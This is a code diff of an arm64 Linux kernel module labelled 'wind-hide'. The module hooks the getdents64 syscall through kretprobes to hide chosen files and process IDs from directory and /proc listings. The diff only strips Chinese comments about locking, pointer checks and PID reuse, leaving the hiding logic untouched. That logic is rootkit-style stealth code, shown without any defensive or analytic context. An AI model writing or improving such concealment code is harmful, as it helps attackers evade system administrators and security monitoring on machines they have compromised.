@@ -20,13 +20,8 @@ static char  hidden_files[MAX_HIDDEN_FILES][NAME_MAX];
 static int   hidden_file_count = 0;
 static pid_t hidden_pids[MAX_HIDDEN_PIDS];
 static int   hidden_pid_count = 0;
-/*
- * hidden_files[] / hidden_pids[] 原来完全无锁：name_is_hidden() 在 kprobe /
- * filldir 热路径里读，而 hide_process()/unhide_all() 在进程上下文里写，
- * 并发时计数与数组会撕裂（数组越界、规则残留）。
- * 这里用一把 spinlock 把读写都串起来；kprobe 上下文是原子的，irqsave 可用。
- * 注意：注册 kprobe（ensure_registered）可能睡眠，必须在锁外做。
- */
+
+ 
 static DEFINE_SPINLOCK(g_hide_lock);
 static const char dot_name[] = ".";
 static bool hide_enable = true;
@@ -158,12 +153,9 @@ static int hide_gd_entry(struct kretprobe_instance *ri, struct pt_regs *regs)
 	struct pt_regs *uregs;
 	uregs = (struct pt_regs *)regs->regs[0];
 	g_wind_hide_entry++;
-	/*
-	 * 只有 __arm64_sys_getdents64 这种 syscall wrapper 的 x0 才是
-	 * pt_regs 指针；ksys_getdents64 / __se_sys_getdents64 的 x0 是
-	 * fd 一个很小的整数，当指针解引用会直接 oops。
-	 * 既然后面只挂 wrapper，这里再加一道高半区校验兜底。
-	 */
+	
+
+ 
 	if ((unsigned long)uregs < 0xffff000000000000ULL)
 		return 0;
 	a->buf = (void __user *)uregs->regs[1];
@@ -314,7 +306,7 @@ int hide_file(const char *path)
 	strncpy(hidden_files[hidden_file_count++], base, NAME_MAX - 1);
 	spin_unlock_irqrestore(&g_hide_lock, flags);
 	}
-	/* 注册探针可能睡眠，锁外做 */
+	 
 	ret = ensure_registered();
 	if (ret)
 		pr_info("[wind-hide] hide_file(%s) 注册探针失败 ret=%d\n", base, ret);
@@ -342,17 +334,13 @@ int hide_process(pid_t pid)
 		hidden_pids[hidden_pid_count++] = pid;
 	}
 	spin_unlock_irqrestore(&g_hide_lock, flags);
-	/* 注册探针可能睡眠，必须放在锁外 */
+	 
 	ret = ensure_registered();
 	pr_info("[wind-hide] hide_process(pid=%d) 探针 ret=%d 已登记=%d\n", pid, ret, hidden_pid_count);
 	return ret;
 }
-/*
- * 回收已退出进程的隐藏登记。
- * hidden_pids[] 存的是数字 pid，name_is_hidden() 也按数字匹配 ——
- * pid 一旦被复用，就会把新进程（包括客户端自己）的 /proc/<pid> 一起抹掉；
- * 而且 64 个槽满了之后 hide_process() 恒返回 -ENOSPC，隐藏静默失效。
- */
+
+ 
 int wind_hide_reap(void)
 {
 	int i = 0, j = 0, n = 0;
@@ -360,7 +348,7 @@ int wind_hide_reap(void)
 	pid_t snap[MAX_HIDDEN_PIDS];
 	int cnt;
 
-	/* 先在锁内取快照，存活检查（可能睡眠/拿 pid 引用）放到锁外 */
+	 
 	spin_lock_irqsave(&g_hide_lock, flags);
 	cnt = hidden_pid_count;
 	if (cnt > MAX_HIDDEN_PIDS)
@@ -415,7 +403,7 @@ int unhide_all(void)
 	{
 		unsigned long flags;
 
-		/* 注销探针（可能睡眠）做完再清表，且清表必须与热路径读互斥 */
+		 
 		spin_lock_irqsave(&g_hide_lock, flags);
 		memset(hidden_files, 0, sizeof(hidden_files));
 		memset(hidden_pids, 0, sizeof(hidden_pids));
